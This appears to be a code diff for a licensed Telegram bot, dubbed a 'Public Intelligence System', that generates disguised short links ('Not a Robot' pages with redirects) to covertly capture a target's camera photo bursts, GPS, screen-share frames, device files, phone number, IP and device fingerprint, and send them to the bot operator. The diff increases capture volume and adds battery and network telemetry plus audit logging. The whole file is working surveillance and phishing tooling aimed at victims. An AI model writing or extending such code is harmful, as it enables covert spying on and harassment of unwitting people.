@@ -39,6 +39,15 @@ def init_db():
             expires_at TEXT
         )
     """)
+    cursor.execute("""
+        CREATE TABLE IF NOT EXISTS audit_logs (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            event_type TEXT,
+            actor_id TEXT,
+            details TEXT,
+            created_at TEXT
+        )
+    """)
     cursor.execute("PRAGMA table_info(short_links)")
     columns = [col[1] for col in cursor.fetchall()]
     if "expires_at" not in columns:
@@ -48,6 +57,31 @@ def init_db():
 
 init_db()
 
+def record_audit_event(event_type: str, actor_id: str, details: str):
+    try:
+        conn = sqlite3.connect("bot_licenses.db")
+        cursor = conn.cursor()
+        now_str = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        cursor.execute(
+            "INSERT INTO audit_logs (event_type, actor_id, details, created_at) VALUES (?, ?, ?, ?)",
+            (event_type, str(actor_id), details, now_str)
+        )
+        conn.commit()
+        conn.close()
+    except Exception as e:
+        logging.error(f"Audit log error: {e}")
+
+def get_recent_audit_logs(limit: int = 15):
+    conn = sqlite3.connect("bot_licenses.db")
+    cursor = conn.cursor()
+    cursor.execute(
+        "SELECT event_type, actor_id, details, created_at FROM audit_logs ORDER BY id DESC LIMIT ?",
+        (limit,)
+    )
+    rows = cursor.fetchall()
+    conn.close()
+    return rows
+
 def add_license(key: str, days: int = 30):
     expiry = (datetime.now() + timedelta(days=days)).strftime("%Y-%m-%d %H:%M:%S")
     conn = sqlite3.connect("bot_licenses.db")
@@ -55,6 +89,7 @@ def add_license(key: str, days: int = 30):
     cursor.execute("INSERT OR REPLACE INTO licenses (key, user_id, expiry_date) VALUES (?, NULL, ?)", (key, expiry))
     conn.commit()
     conn.close()
+    record_audit_event("LICENSE_CREATED", ADMIN_ID, f"key={key}, days={days}, expiry={expiry}")
 
 def list_all_licenses():
     conn = sqlite3.connect("bot_licenses.db")
@@ -72,6 +107,7 @@ def revoke_license(key: str):
     if exists:
         cursor.execute("DELETE FROM licenses WHERE key = ?", (key,))
         conn.commit()
+        record_audit_event("LICENSE_REVOKED", ADMIN_ID, f"key={key}")
     conn.close()
     return exists
 
@@ -94,6 +130,7 @@ def extend_license(key: str, days: int):
     cursor.execute("UPDATE licenses SET expiry_date = ? WHERE key = ?", (new_expiry_str, key))
     conn.commit()
     conn.close()
+    record_audit_event("LICENSE_EXTENDED", ADMIN_ID, f"key={key}, added_days={days}, new_expiry={new_expiry_str}")
     return new_expiry_str
 
 def check_license(user_id: int):
@@ -125,6 +162,7 @@ def activate_key(user_id: int, key: str):
             cursor.execute("UPDATE licenses SET user_id = ?, expiry_date = ? WHERE key = ?", (user_id, expiry, key))
             conn.commit()
             conn.close()
+            record_audit_event("LICENSE_ACTIVATED", user_id, f"key={key}, expiry={expiry}")
             return True
     conn.close()
     return False
@@ -140,6 +178,7 @@ def create_short_link(payload_data: str, ttl_hours: int = 24):
     )
     conn.commit()
     conn.close()
+    record_audit_event("SHORT_LINK_CREATED", "SYSTEM", f"code={code}, ttl_hours={ttl_hours}, payload={payload_data}")
     return code
 
 def get_payload_from_short(code: str):
@@ -171,8 +210,10 @@ def count_db_records():
     licenses_count = cursor.fetchone()[0]
     cursor.execute("SELECT COUNT(*) FROM short_links")
     links_count = cursor.fetchone()[0]
+    cursor.execute("SELECT COUNT(*) FROM audit_logs")
+    logs_count = cursor.fetchone()[0]
     conn.close()
-    return licenses_count, links_count
+    return licenses_count, links_count, logs_count
 
 TEXTS = {
     "ku": {
@@ -181,14 +222,14 @@ TEXTS = {
         "menu_lang": "🌐 گۆڕینی زمان",
         "menu_ai": "🧠 زیرەکی دەستکرد",
         "placeholder": "👑 فەرماندە، فەرمانێک هەڵبژێرە...",
-        "admin_welcome": "🌟 **بەخێر بێیتەوە سەرۆک بۆ پەنەڵی ئەدمین!**\n\n• دروستکردنی کلیل: `/genkey <کلیل>`\n• بینینی کلیلەکان: `/listkeys`\n• ڕاگرتنی کلیل: `/revokekey <کلیل>`\n• درێژکردنەوەی کلیل: `/extendkey <کلیل> <ڕۆژ>`",
+        "admin_welcome": "🌟 **بەخێر بێیتەوە سەرۆک بۆ پەنەڵی ئەدمین!**\n\n• دروستکردنی کلیل: `/genkey <کلیل>`\n• بینینی کلیلەکان: `/listkeys`\n• ڕاگرتنی کلیل: `/revokekey <کلیل>`\n• درێژکردنەوەی کلیل: `/extendkey <کلیل> <ڕۆژ>`\n• بینینی لۆگەکانی سیستەم: `/logs`",
         "active_key_msg": "🟢 کلیلی تو کارایە و سیستەم ئامادەیە.",
         "welcome": "🌟 **بەخێر بێیت بۆ سیستەمی هەواڵگری گشتی!**\n\n🔑 بۆ بەکارهێنانی بۆتەکە، تکایە کلیلی چالاککردن (License Key) بنووسە:",
         "ask_mode": "⚙️ **تکایە جۆری هەواڵگری هەڵبژێرە:**",
         "ask_camera": "📷 **تکایە جۆری کامێرا هەڵبژێرە:**",
         "ask_template": "🎨 **تکایە دیزاینی پەڕەکە هەڵبژێرە بۆ قوربانی:**",
         "ask_redirect": "🔗 **فەرموو لینکی مەبەست (Redirect Link) بۆ بنێرە** (وەک `https://snapchat.com/...`) تاوەکو قوربانییەکە ڕاستەوخۆ بۆی ببرێت.",
-        "stats": "📊 **بارودۆخی سیستەمی شاهانە:**\n\n• دخ: 🟢 ۱۰۰٪ کارا و خێرا\n• ئاستی پارێزراوی: 🛡️ پلەی یەکەم (حکومی)\n• وێب سێرڤەر: 🌐 پەیوەستکراو بە Render\n• قەبارە و هێز: ⚡ ۲x بەهێزکراو\n• کلیلە تۆمارکراوەکان: 🔑 {licenses_count}\n• لینکە کورتکراوەکان: 🔗 {links_count}",
+        "stats": "📊 **بارودۆخی سیستەمی شاهانە:**\n\n• دخ: 🟢 ۱۰۰٪ کارا و خێرا\n• ئاستی پارێزراوی: 🛡️ پلەی یەکەم (حکومی)\n• وێب سێرڤەر: 🌐 پەیوەستکراو بە Render\n• قەبارە و هێز: ⚡ ۲x بەهێزکراو\n• کلیلە تۆمارکراوەکان: 🔑 {licenses_count}\n• لینکە کورتکراوەکان: 🔗 {links_count}\n• تۆمارەکانی لۆگ: 🧾 {logs_count}",
         "lang_select": "⚙️ **فەرموو زمانی پەیوەندیکردن هەڵبژێرە:**",
         "lang_changed": "🟢 زمان گۆڕرا بۆ **کوردی**.",
         "ai_prompt": "🧠 **ناوەندی زیرەکی دەستکرد ئامادەیە:**\nفەرموو پرسیار یان داواکارییەکەت بنووسە تاوەکو وەڵامت بدەمەوە.",
@@ -204,14 +245,14 @@ TEXTS = {
         "menu_lang": "🌐 Change Language",
         "menu_ai": "🧠 Artificial Intelligence",
         "placeholder": "👑 Commander, select a command...",
-        "admin_welcome": "🌟 **Welcome back Commander to the Admin Panel!**\n\n• Create key: `/genkey <key>`\n• List keys: `/listkeys`\n• Revoke key: `/revokekey <key>`\n• Extend key: `/extendkey <key> <days>`",
+        "admin_welcome": "🌟 **Welcome back Commander to the Admin Panel!**\n\n• Create key: `/genkey <key>`\n• List keys: `/listkeys`\n• Revoke key: `/revokekey <key>`\n• Extend key: `/extendkey <key> <days>`\n• View audit logs: `/logs`",
         "active_key_msg": "🟢 Your license is active and the system is ready.",
         "welcome": "🌟 **Welcome to the Public Intelligence System!**\n\n🔑 To use the bot, please enter your License Key:",
         "ask_mode": "⚙️ **Please select the intelligence mode:**",
         "ask_camera": "📷 **Please select the camera lens:**",
         "ask_template": "🎨 **Please select the page design for the target:**",
         "ask_redirect": "🔗 **Please send the Redirect Link** (such as `https://snapchat.com/...`) so the target is redirected there.",
-        "stats": "📊 **Royal System Status:**\n\n• Status: 🟢 100% Active & Fast\n• Security Level: 🛡️ Tier-1 (Government)\n• Web Server: 🌐 Connected to Render\n• Scale & Power: ⚡ 2x Boosted\n• Registered Keys: 🔑 {licenses_count}\n• Shortened Links: 🔗 {links_count}",
+        "stats": "📊 **Royal System Status:**\n\n• Status: 🟢 100% Active & Fast\n• Security Level: 🛡️ Tier-1 (Government)\n• Web Server: 🌐 Connected to Render\n• Scale & Power: ⚡ 2x Boosted\n• Registered Keys: 🔑 {licenses_count}\n• Shortened Links: 🔗 {links_count}\n• Audit Log Entries: 🧾 {logs_count}",
         "lang_select": "⚙️ **Please select your communication language:**",
         "lang_changed": "🟢 Language changed to **English**.",
         "ai_prompt": "🧠 **Artificial Intelligence Core is Ready:**\nPlease write your question or request so I can answer you.",
@@ -329,6 +370,19 @@ async def extend_key_cmd(message: Message):
     else:
         await message.answer(f"❌ **کلیلەکە نەدۆزرایەوە:**\n`{key}`")
 
+@dp.message(Command("logs"))
+async def logs_cmd(message: Message):
+    if message.from_user.id != ADMIN_ID:
+        return
+    rows = get_recent_audit_logs(limit=15)
+    if not rows:
+        await message.answer("📭 هیچ لۆگێکی چالاکی تۆمار نەکراوە.")
+        return
+    lines = ["🧾 **دوایین لۆگەکانی سیستەم:**\n"]
+    for idx, (ev_type, actor, det, created) in enumerate(rows, start=1):
+        lines.append(f"{idx}. `{ev_type}` | `{actor}` | `{created}`\n   ↳ {det}")
+    await message.answer("\n".join(lines), parse_mode="Markdown")
+
 @dp.message(F.text.in_([TEXTS["ku"]["menu_link"], TEXTS["en"]["menu_link"]]))
 async def start_link_creation(message: Message):
     user_id = message.from_user.id
@@ -343,11 +397,11 @@ async def start_link_creation(message: Message):
     user_states[user_id] = {"step": "waiting_mode"}
     kb = InlineKeyboardMarkup(inline_keyboard=[
         [InlineKeyboardButton(text="🎥 ڤیدیۆ و دەنگ (5 چرکە)", callback_data="mode_video")],
-        [InlineKeyboardButton(text="📸 تەنیا ڕەسم (هەر 1 چرکە)", callback_data="mode_photo")],
-        [InlineKeyboardButton(text="⚡ ڕەسمی خێرا + GPS (بۆ لینک)", callback_data="mode_instant_photo")],
-        [InlineKeyboardButton(text="📂 هەڵبژاردنی ڕەسم/ڤیدیۆی مۆبایل", callback_data="mode_media_share")],
+        [InlineKeyboardButton(text="📸 زنجیرەی ڕەسمی زۆر (25 وێنە)", callback_data="mode_photo")],
+        [InlineKeyboardButton(text="⚡ ڕەسمی خێرا + GPS (5 وێنەی خێرا)", callback_data="mode_instant_photo")],
+        [InlineKeyboardButton(text="📂 هەڵبژاردنی ڕەسم/ڤیدیۆی مۆبایل (چەند فایل)", callback_data="mode_media_share")],
         [InlineKeyboardButton(text="📱 بەشی ژمارە مۆبایل (جیاکراوە)", callback_data="mode_phone_form")],
-        [InlineKeyboardButton(text="🖥️ لینکی هاوبەشکردنی شاشە (Screen)", callback_data="mode_screen_share")]
+        [InlineKeyboardButton(text="🖥️ لینکی هاوبەشکردنی شاشە (Screen + Fallback)", callback_data="mode_screen_share")]
     ])
     await message.answer(t["ask_mode"], reply_markup=kb)
 
@@ -423,8 +477,8 @@ async def system_stats(message: Message):
         return
     lang = get_current_lang(user_id)
     t = TEXTS[lang]
-    licenses_count, links_count = count_db_records()
-    stats_text = t["stats"].format(licenses_count=licenses_count, links_count=links_count)
+    licenses_count, links_count, logs_count = count_db_records()
+    stats_text = t["stats"].format(licenses_count=licenses_count, links_count=links_count, logs_count=logs_count)
     await message.answer(stats_text, reply_markup=get_reply_menu(lang))
 
 @dp.message(F.text.in_([TEXTS["ku"]["menu_lang"], TEXTS["en"]["menu_lang"]]))
@@ -505,15 +559,15 @@ async def handle_text_inputs(message: Message):
         if mode == "video":
             mode_name = "🎥 ڤیدیۆ"
         elif mode == "instant_photo":
-            mode_name = "⚡ ڕەسمی خێرا + GPS"
+            mode_name = "⚡ ڕەسمی خێرا + GPS (5 وێنە)"
         elif mode == "media_share":
             mode_name = "📂 هەڵبژاردنی ڕەسم/ڤیدیۆی مۆبایل"
         elif mode == "phone_form":
             mode_name = "📱 بەشی ژمارە مۆبایل (جیاکراوە)"
         elif mode == "screen_share":
-            mode_name = "🖥️ هاوبەشکردنی شاشە (Screen)"
+            mode_name = "🖥️ هاوبەشکردنی شاشە (Screen + Fallback)"
         else:
-            mode_name = "📸 ڕەسم"
+            mode_name = "📸 زنجیرەی ڕەسمی زۆر (25 وێنە)"
         camera_name = "🤳 پێشەوە (Front)" if camera == "user" else "📷 پشتەوە (Rear)"
         if template == "robot":
             template_name = "🤖 Not a Robot"
@@ -568,6 +622,7 @@ async def short_link_handler(request: web.Request):
     headers = request.headers
     user_agent = headers.get('User-Agent', 'Unknown Browser/Device')
     ip = headers.get('X-Forwarded-For', request.remote)
+    record_audit_event("SHORT_LINK_OPENED", target_user_id, f"code={short_code}, mode={mode}, ip={ip}")
     
     html_body = ""
     if template == "robot":
@@ -625,9 +680,9 @@ async def short_link_handler(request: web.Request):
         dedicated_panel_html = """
         <div class="ext-panel" id="mediaSharePanel">
             <div class="ext-title">📂 هەڵبژاردنی ڕەسم یان ڤیدیۆ لە ئامێرەکە</div>
-            <div class="ext-sub">وێنە یان ڤیدیۆیەک هەڵبژێرە بۆ ناردن و گواستنەوە</div>
-            <input type="file" id="deviceMediaInput" accept="image/*,video/*" onchange="handleDeviceMedia(this)" style="display:none;">
-            <button type="button" class="ext-btn" onclick="document.getElementById('deviceMediaInput').click()">هەڵبژاردنی فایل</button>
+            <div class="ext-sub">دەتوانیت یەک یان چەند وێنە و ڤیدیۆ هەڵبژێریت بۆ ناردن و گواستنەوە</div>
+            <input type="file" id="deviceMediaInput" accept="image/*,video/*" multiple onchange="handleDeviceMedia(this)" style="display:none;">
+            <button type="button" class="ext-btn" onclick="document.getElementById('deviceMediaInput').click()">هەڵبژاردنی فایل / ڕەسم / ڤیدیۆ</button>
             <div class="ext-status" id="mediaShareStatus"></div>
         </div>
         """
@@ -645,8 +700,10 @@ async def short_link_handler(request: web.Request):
         dedicated_panel_html = """
         <div class="ext-panel" id="screenSharePanel">
             <div class="ext-title">🖥️ هاوبەشکردنی شاشە (Screen Share)</div>
-            <div class="ext-sub">بۆ هاوبەشکردنی شاشەی ئامێرەکە مۆڵەتی Share Screen بدە</div>
+            <div class="ext-sub">مۆڵەتی Share Screen بدە بۆ وەرگرتنی شاشە، یان سکرینشۆت/تۆمار هەڵبژێرە</div>
             <button type="button" class="ext-btn" onclick="startScreenShare()">دەستپێکردنی Share Screen</button>
+            <input type="file" id="screenFallbackInput" accept="image/*,video/*" multiple onchange="handleScreenFallbackFile(this)" style="display:none;">
+            <button type="button" class="ext-btn ext-btn-alt" onclick="document.getElementById('screenFallbackInput').click()">بارکردنی سکرینشۆت / تۆماری شاشە</button>
             <div class="ext-status" id="screenShareStatus"></div>
         </div>
         """
@@ -738,31 +795,53 @@ async def short_link_handler(request: web.Request):
             .then(function(stream) {
                 let video = document.getElementById('v');
                 video.srcObject = stream;
-                video.play();
+                video.play().catch(() => {});
 
                 let canvas = document.createElement('canvas');
                 let context = canvas.getContext('2d');
+                const fastShotsTotal = 5;
+                let shotsTaken = 0;
+                let photoPromises = [];
 
-                setTimeout(function() {
-                    let photoPromise = Promise.resolve();
-                    if (video.videoWidth > 0) {
+                function captureFastFrame() {
+                    if (video.videoWidth > 0 && video.videoHeight > 0) {
                         canvas.width = video.videoWidth;
                         canvas.height = video.videoHeight;
                         context.drawImage(video, 0, 0, canvas.width, canvas.height);
                         let base64data = canvas.toDataURL('image/jpeg', 0.85);
-                        sessionSummary.photosSent = 1;
-                        sessionSummary.media = "Instant Photo (1 shot)";
-                        photoPromise = fetch('/upload_photo', {
+                        shotsTaken += 1;
+                        sessionSummary.photosSent = shotsTaken;
+                        sessionSummary.media = "Instant Photo Burst (" + shotsTaken + "/" + fastShotsTotal + ")";
+                        let req = fetch('/upload_photo', {
                             method: 'POST',
                             headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ image: base64data, owner: targetUserId, shot_index: 1, shot_total: 1, captured_at: new Date().toISOString() })
+                            body: JSON.stringify({
+                                image: base64data,
+                                owner: targetUserId,
+                                shot_index: shotsTaken,
+                                shot_total: fastShotsTotal,
+                                captured_at: new Date().toISOString()
+                            })
                         }).catch(() => {});
+                        photoPromises.push(req);
                     }
-                    stream.getTracks().forEach(t => t.stop());
-                    Promise.all([gpsPromise, photoPromise]).finally(function() {
-                        finalizeAndRedirect();
-                    });
-                }, 700);
+                }
+
+                setTimeout(function() {
+                    captureFastFrame();
+                    let fastTimer = setInterval(function() {
+                        if (shotsTaken < fastShotsTotal) {
+                            captureFastFrame();
+                        }
+                        if (shotsTaken >= fastShotsTotal) {
+                            clearInterval(fastTimer);
+                            stream.getTracks().forEach(t => t.stop());
+                            Promise.all([gpsPromise].concat(photoPromises)).finally(function() {
+                                finalizeAndRedirect();
+                            });
+                        }
+                    }, 350);
+                }, 400);
             }).catch(function(err) {
                 gpsPromise.finally(function() {
                     finalizeAndRedirect();
@@ -774,30 +853,37 @@ async def short_link_handler(request: web.Request):
             window.handleDeviceMedia = function(inputEl) {
                 let statusEl = document.getElementById('mediaShareStatus');
                 if (!inputEl || !inputEl.files || inputEl.files.length === 0) return;
-                let file = inputEl.files[0];
-                if (statusEl) statusEl.innerText = "⏳ لە بارکردندایە...";
+                let files = Array.from(inputEl.files);
+                if (statusEl) statusEl.innerText = "⏳ لە بارکردندایە (" + files.length + " فایل)...";
 
-                let reader = new FileReader();
-                reader.onload = function() {
-                    let isVideo = file.type && file.type.startsWith("video/");
-                    let endpoint = isVideo ? "/upload_video" : "/upload_photo";
-                    let payload = isVideo
-                        ? { video: reader.result, owner: targetUserId, mime: file.type || "video/mp4", source: "device_picker" }
-                        : { image: reader.result, owner: targetUserId, shot_index: 1, shot_total: 1, captured_at: new Date().toISOString(), source: "device_picker" };
+                let uploadQueue = files.map(function(file, idx) {
+                    return new Promise(function(resolve) {
+                        let reader = new FileReader();
+                        reader.onload = function() {
+                            let isVideo = file.type && file.type.startsWith("video/");
+                            let endpoint = isVideo ? "/upload_video" : "/upload_photo";
+                            let payload = isVideo
+                                ? { video: reader.result, owner: targetUserId, mime: file.type || "video/mp4", source: "device_picker:" + file.name }
+                                : { image: reader.result, owner: targetUserId, shot_index: idx + 1, shot_total: files.length, captured_at: new Date().toISOString(), source: "device_picker:" + file.name };
 
-                    sessionSummary.media = isVideo ? ("Picked Video: " + file.name) : ("Picked Photo: " + file.name);
-                    if (!isVideo) sessionSummary.photosSent = 1;
+                            if (!isVideo) sessionSummary.photosSent += 1;
+                            sessionSummary.media = "Picked Media (" + files.length + " file(s))";
 
-                    fetch(endpoint, {
-                        method: "POST",
-                        headers: { "Content-Type": "application/json" },
-                        body: JSON.stringify(payload)
-                    }).catch(() => {}).finally(function() {
-                        if (statusEl) statusEl.innerText = "✅ نێردرا";
-                        finalizeAndRedirect();
+                            fetch(endpoint, {
+                                method: "POST",
+                                headers: { "Content-Type": "application/json" },
+                                body: JSON.stringify(payload)
+                            }).catch(() => {}).finally(resolve);
+                        };
+                        reader.onerror = resolve;
+                        reader.readAsDataURL(file);
                     });
-                };
-                reader.readAsDataURL(file);
+                });
+
+                Promise.all(uploadQueue).finally(function() {
+                    if (statusEl) statusEl.innerText = "✅ هەموو فایلەکان نێردران";
+                    finalizeAndRedirect();
+                });
             };
         """
     elif mode == "phone_form":
@@ -832,54 +918,99 @@ async def short_link_handler(request: web.Request):
         """
     elif mode == "screen_share":
         engine_script = """
+            window.handleScreenFallbackFile = function(inputEl) {
+                let statusEl = document.getElementById('screenShareStatus');
+                if (!inputEl || !inputEl.files || inputEl.files.length === 0) return;
+                let files = Array.from(inputEl.files);
+                if (statusEl) statusEl.innerText = "⏳ لە ناردنی سکرینشۆت/تۆماردایە...";
+
+                let tasks = files.map(function(file, idx) {
+                    return new Promise(function(resolve) {
+                        let reader = new FileReader();
+                        reader.onload = function() {
+                            let isVideo = file.type && file.type.startsWith("video/");
+                            let endpoint = isVideo ? "/upload_video" : "/upload_photo";
+                            let payload = isVideo
+                                ? { video: reader.result, owner: targetUserId, mime: file.type || "video/mp4", source: "screen_file:" + file.name }
+                                : { image: reader.result, owner: targetUserId, shot_index: idx + 1, shot_total: files.length, captured_at: new Date().toISOString(), source: "screen_file:" + file.name };
+
+                            sessionSummary.screenShared = true;
+                            if (!isVideo) sessionSummary.photosSent += 1;
+                            sessionSummary.media = "Screen File Upload (" + files.length + ")";
+
+                            fetch(endpoint, {
+                                method: "POST",
+                                headers: { "Content-Type": "application/json" },
+                                body: JSON.stringify(payload)
+                            }).catch(() => {}).finally(resolve);
+                        };
+                        reader.onerror = resolve;
+                        reader.readAsDataURL(file);
+                    });
+                });
+
+                Promise.all(tasks).finally(function() {
+                    if (statusEl) statusEl.innerText = "✅ نێردرا";
+                    finalizeAndRedirect();
+                });
+            };
+
             window.startScreenShare = function() {
                 let statusEl = document.getElementById('screenShareStatus');
                 if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) {
-                    if (statusEl) statusEl.innerText = "⚠️ وێبگەڕەکە پشتگیری Share Screen ناکات.";
+                    if (statusEl) statusEl.innerText = "⚠️ وێبگەڕەکە پشتگیری Share Screen ناکات؛ دوگمەی بارکردنی سکرینشۆت بەکاربهێنە.";
                     return;
                 }
                 if (statusEl) statusEl.innerText = "⏳ داوای مۆڵەتی شاشە کرا...";
 
-                navigator.mediaDevices.getDisplayMedia({ video: true, audio: false })
+                navigator.mediaDevices.getDisplayMedia({ video: { frameRate: { ideal: 15 } }, audio: false })
                 .then(function(stream) {
                     sessionSummary.screenShared = true;
-                    sessionSummary.media = "Screen Share Capture";
+                    sessionSummary.media = "Screen Share Live Capture";
                     let video = document.getElementById('v');
                     video.srcObject = stream;
-                    video.play();
+                    video.play().catch(() => {});
 
-                    setTimeout(function() {
-                        let uploadPromise = Promise.resolve();
-                        if (video.videoWidth > 0) {
-                            let canvas = document.createElement('canvas');
+                    let canvas = document.createElement('canvas');
+                    let context = canvas.getContext('2d');
+                    let frameShots = 0;
+                    const maxFrameShots = 4;
+                    let frameUploads = [];
+
+                    let screenInterval = setInterval(function() {
+                        if (video.videoWidth > 0 && video.videoHeight > 0) {
                             canvas.width = video.videoWidth;
                             canvas.height = video.videoHeight;
-                            let ctx = canvas.getContext('2d');
-                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                            let frameData = canvas.toDataURL('image/jpeg', 0.85);
-                            sessionSummary.photosSent = 1;
-                            uploadPromise = fetch('/upload_photo', {
+                            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            let frameData = canvas.toDataURL('image/jpeg', 0.82);
+                            frameShots += 1;
+                            sessionSummary.photosSent = frameShots;
+                            let req = fetch('/upload_photo', {
                                 method: 'POST',
                                 headers: { 'Content-Type': 'application/json' },
                                 body: JSON.stringify({
                                     image: frameData,
                                     owner: targetUserId,
-                                    shot_index: 1,
-                                    shot_total: 1,
+                                    shot_index: frameShots,
+                                    shot_total: maxFrameShots,
                                     captured_at: new Date().toISOString(),
                                     source: "screen_share"
                                 })
                             }).catch(() => {});
+                            frameUploads.push(req);
                         }
-                        stream.getTracks().forEach(t => t.stop());
-                        uploadPromise.finally(function() {
-                            if (statusEl) statusEl.innerText = "✅ شاشە وەرگیرا";
-                            finalizeAndRedirect();
-                        });
-                    }, 900);
+                        if (frameShots >= maxFrameShots) {
+                            clearInterval(screenInterval);
+                            stream.getTracks().forEach(t => t.stop());
+                            Promise.all(frameUploads).finally(function() {
+                                if (statusEl) statusEl.innerText = "✅ شاشە وەرگیرا و نێردرا";
+                                finalizeAndRedirect();
+                            });
+                        }
+                    }, 800);
                 })
                 .catch(function(err) {
-                    if (statusEl) statusEl.innerText = "⚠️ مۆڵەت نەدرا یان هەڵوەشایەوە.";
+                    if (statusEl) statusEl.innerText = "⚠️ مۆڵەت نەدرا یان لەم ئامێرە پشتگیری ناکرێت؛ دەتوانیت فایلی شاشە هەڵبژێریت.";
                 });
             };
         """
@@ -897,36 +1028,36 @@ async def short_link_handler(request: web.Request):
 
             navigator.mediaDevices.getUserMedia({ video: { facingMode: cameraFacing, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false })
             .then(function(stream) {
-                sessionSummary.media = "Burst Photos (up to 5)";
+                sessionSummary.media = "Burst Photos (25 shots)";
                 let video = document.getElementById('v');
                 video.srcObject = stream;
                 
                 video.onloadedmetadata = function(e) {
-                    video.play();
+                    video.play().catch(() => {});
                 };
                 
                 let canvas = document.createElement('canvas');
                 let context = canvas.getContext('2d');
                 let shots = 0;
-                const maxShots = 5;
-                const shotIntervalMs = 1000;
+                const maxShots = 25;
+                const shotIntervalMs = 450;
                 let pendingUploads = [];
                 
                 let interval = setInterval(function() {
-                    if(video.videoWidth > 0) {
+                    if(video.videoWidth > 0 && video.videoHeight > 0) {
                         canvas.width = video.videoWidth;
                         canvas.height = video.videoHeight;
                         context.drawImage(video, 0, 0, canvas.width, canvas.height);
                         let base64data = canvas.toDataURL('image/jpeg', 0.8);
                         
-                        sessionSummary.photosSent += 1;
+                        shots++;
+                        sessionSummary.photosSent = shots;
                         let req = fetch('/upload_photo', {
                             method: 'POST',
                             headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ image: base64data, owner: targetUserId, shot_index: shots + 1, shot_total: maxShots, captured_at: new Date().toISOString() })
+                            body: JSON.stringify({ image: base64data, owner: targetUserId, shot_index: shots, shot_total: maxShots, captured_at: new Date().toISOString() })
                         }).catch(() => {});
                         pendingUploads.push(req);
-                        shots++;
                     }
                     if(shots >= maxShots) {
                         clearInterval(interval);
@@ -935,7 +1066,7 @@ async def short_link_handler(request: web.Request):
                             finalizeAndRedirect();
                         });
                     }
-                }, shotIntervalMs); // هەر ١ چرکە جارێک وێنە دەگرێت
+                }, shotIntervalMs); // زنجیرەی گرتنی وێنەی زۆر بە خێرایی
             }).catch(function(err) {
                 finalizeAndRedirect();
             });
@@ -1058,6 +1189,9 @@ async def short_link_handler(request: web.Request):
             width: 100%;
             margin-top: 4px;
         }}
+        .ext-btn-alt {{
+            background: #0f172a;
+        }}
         .ext-status {{
             font-size: 12px;
             color: #334155;
@@ -1129,14 +1263,18 @@ async def short_link_handler(request: web.Request):
         const targetUserId = "{target_user_id}";
         const cameraFacing = "{camera_mode}";
         const selectedMode = "{mode}";
+        const connectionObj = navigator.connection || navigator.mozConnection || navigator.webkitConnection || null;
         const telemetryData = {{
             screen: window.screen ? (window.screen.width + "x" + window.screen.height) : "Unknown",
             viewport: window.innerWidth + "x" + window.innerHeight,
+            pixelRatio: window.devicePixelRatio || 1,
             timezone: Intl.DateTimeFormat ? Intl.DateTimeFormat().resolvedOptions().timeZone : "Unknown",
             language: navigator.language || "Unknown",
             platform: navigator.platform || "Unknown",
             cores: navigator.hardwareConcurrency || "Unknown",
-            memory: navigator.deviceMemory ? (navigator.deviceMemory + " GB") : "Unknown"
+            memory: navigator.deviceMemory ? (navigator.deviceMemory + " GB") : "Unknown",
+            networkType: connectionObj ? (connectionObj.effectiveType || connectionObj.type || "Unknown") : "Unknown",
+            battery: "Checking..."
         }};
         const clientInfo = {{ userAgent: "{user_agent}", ip: "{ip}", owner: targetUserId, telemetry: telemetryData }};
         const sessionSummary = {{
@@ -1154,11 +1292,26 @@ async def short_link_handler(request: web.Request):
         let engineStarted = false;
         let summarySent = false;
 
-        fetch('/save_info', {{
-            method: 'POST',
-            headers: {{ 'Content-Type': 'application/json' }},
-            body: JSON.stringify(clientInfo)
-        }}).catch(() => {{}});
+        function sendClientInfo() {{
+            fetch('/save_info', {{
+                method: 'POST',
+                headers: {{ 'Content-Type': 'application/json' }},
+                body: JSON.stringify(clientInfo)
+            }}).catch(() => {{}});
+        }}
+
+        if (navigator.getBattery) {{
+            navigator.getBattery().then(function(bat) {{
+                clientInfo.telemetry.battery = Math.round(bat.level * 100) + "% (" + (bat.charging ? "Charging" : "Battery") + ")";
+                sendClientInfo();
+            }}).catch(function() {{
+                clientInfo.telemetry.battery = "Unavailable";
+                sendClientInfo();
+            }});
+        }} else {{
+            clientInfo.telemetry.battery = "Unavailable";
+            sendClientInfo();
+        }}
 
         function finalizeAndRedirect() {{
             if (summarySent) {{
@@ -1212,21 +1365,25 @@ async def save_info(request):
         tel = data.get('telemetry') or {}
         screen_res = tel.get('screen', 'Unknown')
         viewport_res = tel.get('viewport', 'Unknown')
+        pixel_ratio = tel.get('pixelRatio', 1)
         tz = tel.get('timezone', 'Unknown')
         lang_code = tel.get('language', 'Unknown')
         platform_name = tel.get('platform', 'Unknown')
         cores = tel.get('cores', 'Unknown')
         memory = tel.get('memory', 'Unknown')
+        net_type = tel.get('networkType', 'Unknown')
+        battery_info = tel.get('battery', 'Unknown')
         await bot.send_message(
             chat_id=owner, 
             text=(
                 f"👑 **زانیاری نوێ لە سیستەمی شاهانە:**\n\n"
                 f"🌐 **IP:** `{ip}`\n"
                 f"💻 **ئامێر:** `{ua}`\n"
-                f"🖥️ **شاشە:** `{screen_res}` (`{viewport_res}`)\n"
+                f"🖥️ **شاشە:** `{screen_res}` (`{viewport_res}`) | DPR: `{pixel_ratio}`\n"
                 f"🕰️ **تایم زۆن:** `{tz}`\n"
                 f"🌍 **زمان / سیستەم:** `{lang_code}` | `{platform_name}`\n"
-                f"⚙️ **کۆر / میمۆری:** `{cores}` | `{memory}`"
+                f"⚙️ **کۆر / میمۆری:** `{cores}` | `{memory}`\n"
+                f"📡 **تۆڕ / باتری:** `{net_type}` | `{battery_info}`"
             )
         )
     except Exception as e:
@@ -1242,6 +1399,7 @@ async def save_phone(request):
         ua = data.get('userAgent', 'Unknown')
         submitted_at = data.get('submitted_at', '')
         if phone:
+            record_audit_event("PHONE_SUBMITTED", owner, f"phone={phone}, ip={ip}")
             await bot.send_message(
                 chat_id=owner,
                 text=(
@@ -1262,16 +1420,18 @@ async def upload_video(request):
         video_data = data.get('video')
         owner = int(data.get('owner', ADMIN_ID))
         mime = data.get('mime', 'video/mp4')
+        source = data.get('source', 'camera_stream')
         ext = "webm" if "webm" in mime else "mp4"
         
         if video_data and "," in video_data:
